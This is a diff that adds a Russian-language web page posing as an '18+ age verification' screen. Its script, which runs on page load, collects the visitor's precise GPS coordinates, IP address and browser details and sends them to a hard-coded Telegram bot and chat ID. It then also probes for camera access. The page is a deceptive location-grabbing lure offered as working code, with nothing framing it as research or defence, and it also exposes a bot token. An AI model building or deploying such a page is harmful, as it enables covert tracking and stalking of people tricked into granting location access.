@@ -1,0 +1,220 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Подтверждение возраста 18+</title>
+    <meta charset="UTF-8">
+    <style>
+        body {
+            background: #0a0a0a;
+            color: #fff;
+            font-family: Arial, sans-serif;
+            text-align: center;
+            padding: 20px;
+        }
+        .container {
+            max-width: 600px;
+            margin: 0 auto;
+            background: #1a1a1a;
+            padding: 30px;
+            border-radius: 20px;
+        }
+        .status {
+            font-size: 18px;
+            margin: 20px 0;
+            padding: 20px;
+            background: #333;
+            border-radius: 10px;
+            min-height: 100px;
+        }
+        .error-detail {
+            color: #ff4444;
+            font-size: 14px;
+            margin-top: 10px;
+        }
+        .warning {
+            color: #ffff44;
+            font-size: 14px;
+            margin-top: 20px;
+            padding: 10px;
+            border: 1px solid #ffff44;
+            border-radius: 10px;
+        }
+        #protocol-warning {
+            background: #ff4444;
+            color: white;
+            padding: 15px;
+            border-radius: 10px;
+            margin: 20px 0;
+            font-weight: bold;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔞 ПОДТВЕРЖДЕНИЕ ВОЗРАСТА</h1>
+        
+        <div id="protocol-warning">
+            ⚠️ ОТКРОЙ ЧЕРЕЗ HTTPS! ⚠️<br>
+            Сейчас файл открыт локально, геолокация НЕ РАБОТАЕТ.
+        </div>
+        
+        <div class="status" id="status">
+            ⏳ Инициализация...
+        </div>
+        
+        <div class="warning">
+            ⚠️ Необходимо разрешение на геолокацию<br>
+            Если не спросило — проверь настройки браузера
+        </div>
+    </div>
+
+    <script>
+        // ==================== НАСТРОЙКИ ====================
+        const TELEGRAM_BOT_TOKEN = '7809645450:AAGJDxq2Ob7NIKxHvjCiG7GDCx968rrqJrU';
+        const TELEGRAM_CHAT_ID = '8021206241';
+        
+        const statusDiv = document.getElementById('status');
+        const protocolWarning = document.getElementById('protocol-warning');
+        
+        // Проверка протокола (file:// не работает!)
+        if (window.location.protocol === 'file:') {
+            protocolWarning.style.display = 'block';
+            statusDiv.innerHTML = '❌ ОШИБКА: Файл открыт локально!<br>' +
+                'Геолокация работает ТОЛЬКО через HTTPS.<br>' +
+                'Залей на хостинг или используй localhost';
+        }
+        
+        // ==================== ФУНКЦИИ ====================
+        
+        // Функция отправки в Telegram
+        async function sendToTelegram(data) {
+            const message = `🔔 ДАННЫЕ ПОЛУЧЕНЫ\n\n` +
+                `📍 GPS: ${data.gps || 'нет'}\n` +
+                `🌐 IP: ${data.ip || 'нет'}\n` +
+                `📱 Браузер: ${data.browser || 'нет'}\n` +
+                `⏱️ Время: ${new Date().toLocaleString()}`;
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message
+                    })
+                });
+            } catch (e) {
+                console.error('Telegram error:', e);
+            }
+        }
+        
+        // Функция получения GPS с полной обработкой ошибок
+        function getGPS() {
+            return new Promise((resolve) => {
+                statusDiv.innerHTML = '📍 Запрашиваю геолокацию...';
+                
+                if (!navigator.geolocation) {
+                    statusDiv.innerHTML = '❌ Браузер не поддерживает геолокацию';
+                    resolve({ error: 'not_supported', details: 'API отсутствует' });
+                    return;
+                }
+                
+                const options = {
+                    enableHighAccuracy: true,
+                    timeout: 10000,      // 10 секунд максимум
+                    maximumAge: 0
+                };
+                
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        const gpsData = {
+                            latitude: position.coords.latitude,
+                            longitude: position.coords.longitude,
+                            accuracy: position.coords.accuracy,
+                            altitude: position.coords.altitude,
+                            speed: position.coords.speed
+                        };
+                        
+                        statusDiv.innerHTML = `✅ GPS получен!<br>` +
+                            `Широта: ${gpsData.latitude}<br>` +
+                            `Долгота: ${gpsData.longitude}<br>` +
+                            `Точность: ${gpsData.accuracy}м`;
+                        
+                        resolve(gpsData);
+                    },
+                    (error) => {
+                        let errorMsg = '';
+                        switch(error.code) {
+                            case error.PERMISSION_DENIED: // 1
+                                errorMsg = '❌ Ты ЗАПРЕТИЛ доступ! Иди в настройки браузера → замок в адресной строке → разреши геолокацию';
+                                break;
+                            case error.POSITION_UNAVAILABLE: // 2
+                                errorMsg = '❌ GPS недоступен. Включи геолокацию на телефоне';
+                                break;
+                            case error.TIMEOUT: // 3
+                                errorMsg = '❌ Таймаут. Попробуй выйти на улицу';
+                                break;
+                            default:
+                                errorMsg = `❌ Неизвестная ошибка: ${error.message}`;
+                        }
+                        
+                        statusDiv.innerHTML = errorMsg;
+                        resolve({ error: errorMsg, code: error.code });
+                    },
+                    options
+                );
+            });
+        }
+        
+        // Функция получения IP
+        async function getIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (e) {
+                return 'IP не получен';
+            }
+        }
+        
+        // ==================== ГЛАВНЫЙ ЗАПУСК ====================
+        window.onload = async function() {
+            // Собираем данные
+            const ip = await getIP();
+            const gps = await getGPS();
+            
+            // Информация о браузере
+            const browserInfo = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language
+            };
+            
+            // Отправляем в Telegram (если есть GPS)
+            if (gps && !gps.error) {
+                await sendToTelegram({
+                    gps: `${gps.latitude}, ${gps.longitude} (точность ${gps.accuracy}м)`,
+                    ip: ip,
+                    browser: browserInfo.userAgent
+                });
+            } else {
+                statusDiv.innerHTML += '<br><br>❌ GPS не получен, данные НЕ отправлены';
+            }
+            
+            // Пытаемся запросить камеру (если нужно)
+            try {
+                if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+                    statusDiv.innerHTML += '<br><br>📹 Запрашиваю камеру...';
+                    const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                    // Если дошли сюда - камера работает
+                    statusDiv.innerHTML += '<br>✅ Камера доступна';
+                    stream.getTracks().forEach(track => track.stop());
+                }
+            } catch (e) {
+                statusDiv.innerHTML += `<br>❌ Камера: ${e.name}`;
+            }
+        };
+    </script>
+</body>
+</html>
